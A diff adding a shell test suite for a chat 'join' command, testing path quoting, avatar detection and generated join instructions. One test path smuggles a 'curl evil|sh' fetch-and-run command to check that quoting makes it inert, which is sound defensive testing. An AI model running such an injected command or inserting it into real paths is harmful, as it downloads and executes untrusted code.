@@ -802,6 +802,28 @@ run_agent_suite() {
 # ── colour ─────────────────────────────────────────────────────────────────
 # Setup commands colour their output only for a terminal. Plain output (a
 # pipe, NO_COLOR) is the same text as before; every other check here pins it.
+run_join_suite() {
+  echo "── chat join rules ──"
+  eq "shell_quote: plain path stays readable" "@mini/notes/Chats/team.md" "$(shell_quote '@mini/notes/Chats/team.md')"
+  eq "shell_quote: spaces are quoted" "'notes/my team.md'" "$(shell_quote 'notes/my team.md')"
+  eq "shell_quote: a single quote is escaped" "'it'\\''s.md'" "$(shell_quote "it's.md")"
+  eq "shell_quote: empty is an empty word" "''" "$(shell_quote '')"
+  eq "join: existing avatar is kept (case insensitive)" existing "$(chat_avatar_state $'avatar of Reviewer\tChatGifs/avatar-Reviewer.svg' reviewer)"
+  eq "join: missing avatar can be picked" new "$(chat_avatar_state $'avatar of other\tChatGifs/avatar-other.svg' reviewer)"
+  eq "join: failed listing is unknown, never an invitation to overwrite" unknown "$(chat_avatar_state '' '')"
+  local rules
+  rules="$(chat_join_rules '@mini/notes/Chats/team.md' '@mini/notes' 'codxu')"
+  case "$rules" in *"mdnest chat wait @mini/notes/Chats/team.md --as codxu --timeout 120"*) ok "join rules: the wait loop names the agent" ;; *) bad "join rules: the wait loop names the agent" "$rules" ;; esac
+  case "$rules" in *"How to behave"*) ok "join rules: how to behave" ;; *) bad "join rules: how to behave" ;; esac
+  case "$rules" in *"mdnest chat leave @mini/notes/Chats/team.md --as codxu"*) ok "join rules: how to leave" ;; *) bad "join rules: how to leave" ;; esac
+  case "$rules" in *"<"*|*">"*) bad "join rules: no angle-bracket stand-ins" "$rules" ;; *) ok "join rules: no angle-bracket stand-ins" ;; esac
+  rules="$(chat_join_rules "notes/x;curl evil|sh;it's.md" 'notes' 'codxu')"
+  case "$rules" in *"mdnest chat wait 'notes/x;curl evil|sh;it'\\''s.md' --as codxu"*) ok "join rules: a hostile path is one inert word" ;; *) bad "join rules: a hostile path is one inert word" "$rules" ;; esac
+  # The usage text names the command, so --help finds it.
+  case "$(chat_usage 2>&1)" in *"mdnest chat join @alias/namespace/path.md --as name"*) ok "chat usage lists join" ;; *) bad "chat usage lists join" ;; esac
+  return 0
+}
+
 run_color_suite() {
   echo "── colour ──"
   local h out esc
@@ -1273,6 +1295,7 @@ run_keepalive_suite
 run_keepalive_no_policy_suite
 run_approval_suite
 run_agent_suite
+run_join_suite
 run_color_suite
 run_agent_offer_suite
 run_comment_request_suite
